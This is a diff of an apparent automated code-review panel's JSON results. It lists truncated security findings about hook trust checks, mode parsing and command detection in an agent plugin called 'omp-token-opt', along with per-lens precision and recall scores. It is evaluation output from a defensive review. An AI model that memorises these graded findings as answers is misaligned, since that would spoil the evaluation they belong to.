-      "plugins/omp-token-opt/src/host/omp.ts|security|On a cannot-ask omp host a valid rtk rewrite is deliberately suppressed and missing/suppressed rtk returns {failed:true}"
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|The hooks' trusted_meta() now trusts files owned by the current user (owner 0 or me_uid) and checks only the target file",
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|trusted_meta mode parsing misses modes whose owner digit is zero: stat -c %a and stat -f %Lp print 77 for mode 077 and 7",
+      "plugins/omp-token-opt/src/core.ts|security|Already-rtk detection only matches the literal prefix rtk followed by a space. Shell-equivalent spellings with a tab sep",
+      "plugins/omp-token-opt/src/core.ts|security|DELEGATION_TOOLS contains skill/task/agent but not subagent, while KNOWN_NON_SHELL_TOOLS contains subagent. A Subagent c",
+      "plugins/omp-token-opt/src/core.ts|security|DELEGATION_TOOLS omits subagent although KNOWN_NON_SHELL_TOOLS includes it. For a Subagent call with one command field, ",
+      "plugins/omp-token-opt/src/core.ts|security|core.ts hasTrustedOwnershipAndMode() trusts root- OR current-user-owned files and stops ancestor checks at the Cellar/tr",
+      "plugins/omp-token-opt/src/core.ts|security|isCommandFieldName() still misses plausible command-carrying aliases: the carrier set {shell,script,scripts,exec,execute"
     ]
   },
   "perLens": [
@@ -453,7 +358,7 @@
     },
     {
       "lens": "ember",
-      "raised": 6,
+      "raised": 2,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -467,7 +372,7 @@
     },
     {
       "lens": "security",
-      "raised": 5,
+      "raised": 4,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -481,7 +386,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-2c5033029c1e",
+    "runId": "ci-swcstudiospace/ultrathink-531-644baf8a9c78",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
